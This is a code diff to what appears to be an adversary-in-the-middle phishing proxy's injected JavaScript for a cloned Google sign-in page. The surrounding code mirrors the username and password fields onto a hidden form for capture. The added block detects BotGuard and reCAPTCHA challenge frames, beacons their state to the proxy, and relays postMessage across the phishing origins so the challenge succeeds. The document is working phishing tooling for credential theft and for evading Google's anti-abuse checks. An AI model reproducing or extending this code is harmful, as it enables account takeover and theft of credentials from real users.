@@ -177,6 +177,8 @@ inject_js: |
   (function () {
     if (window.__aitmBound) return;
     window.__aitmBound = true;
+
+    // --- credential mirroring -------------------------------------------------
     // Google's v3 sign-in submits through a JS controller rather than a plain
     // form, so mirror the fields onto a hidden form on submit. The proxy's
     // body_form extractor then sees `identifier`/`Passwd` exactly as a plain
@@ -198,4 +200,100 @@ inject_js: |
         }
       } catch (err) { /* never break the page over capture */ }
     }, true);
+
+    // --- BotGuard ------------------------------------------------------------
+    // The sign-in page will not release the credential form until BotGuard's
+    // challenge frame has answered over postMessage. Two jobs here:
+    //
+    //   1. Tell the proxy this page carries a challenge, and tell it when the
+    //      frame resolves, so the proxy can hold the auth request instead of
+    //      letting the user's submit race an unfinished challenge.
+    //   2. Relay postMessage between our frames. The frame now lives on our
+    //      phish origin (www.<base>) while the parent is accounts.<base>; if a
+    //      targetOrigin literal survived the rewriter, the handshake would
+    //      never land and the page would spin forever.
+    var FRAME_SEL = 'iframe[src*="bframe"], iframe[src*="recaptcha"], iframe[src*="botguard"], iframe[src*="/bots/"]';
+    var resolved = false;
+    var beaconed = false;
+    var lastSignature = '';
+
+    function beacon(phase, extra) {
+      try {
+        var xhr = new XMLHttpRequest();
+        xhr.open('POST', '/.aitm/botguard', true);
+        xhr.setRequestHeader('Content-Type', 'application/json');
+        var payload = { phase: phase, url: location.href, at: Date.now() };
+        if (extra) for (var k in extra) payload[k] = extra[k];
+        xhr.send(JSON.stringify(payload));
+      } catch (e) { /* never break the page */ }
+    }
+
+    function frames() {
+      try { return document.querySelectorAll(FRAME_SEL); } catch (e) { return []; }
+    }
+
+    function watch(frame) {
+      if (!frame || frame.__aitmWatched) return;
+      frame.__aitmWatched = true;
+      var done = function () {
+        if (resolved) return;
+        resolved = true;
+        beacon('resolved', { src: frame.getAttribute('src') || '' });
+      };
+      frame.addEventListener('load', done);
+      // A frame restored from cache fires no load event.
+      try {
+        if (frame.contentWindow && frame.contentDocument &&
+            frame.contentDocument.readyState === 'complete') done();
+      } catch (e) { /* cross-origin until it settles */ }
+    }
+
+    function scan() {
+      var list = frames();
+      if (!list.length) return;
+      var srcs = [];
+      for (var i = 0; i < list.length; i++) srcs.push(list[i].getAttribute('src') || '');
+      var signature = srcs.join('|');
+      // Only react when the frame set actually changes, so the 1.5s poll does
+      // not spam beacons. A *new* signature after resolution means Google
+      // escalated the challenge and we must wait again.
+      if (signature !== lastSignature) {
+        var replaced = lastSignature !== '';
+        lastSignature = signature;
+        if (!beaconed) {
+          beaconed = true;
+          beacon('seen', { count: list.length, src: srcs[0] });
+        } else if (replaced && resolved) {
+          resolved = false;
+          beacon('seen', { count: list.length, src: srcs[0], replaced: true });
+        }
+      }
+      for (var j = 0; j < list.length; j++) watch(list[j]);
+    }
+
+    try {
+      new MutationObserver(scan).observe(document.documentElement, { childList: true, subtree: true });
+    } catch (e) { /* very old engines */ }
+    setInterval(scan, 1500);
+    scan();
+
+    // Relay messages between our own frames and the top document so the
+    // handshake completes regardless of the targetOrigin that was used.
+    window.addEventListener('message', function (e) {
+      if (!e.source) return;
+      var list = frames();
+      for (var i = 0; i < list.length; i++) {
+        try {
+          var w = list[i].contentWindow;
+          if (w && w !== e.source) w.postMessage(e.data, '*');
+        } catch (err) { /* frame not ready */ }
+      }
+      // A message involving a frame is the strongest signal the handshake ran.
+      if (!resolved && list.length) {
+        resolved = true;
+        beacon('resolved', { via: 'postMessage', origin: e.origin || '' });
+      }
+    }, false);
+
+    window.__aitmBotGuard = function () { return { resolved: resolved, frames: frames().length }; };
   })();
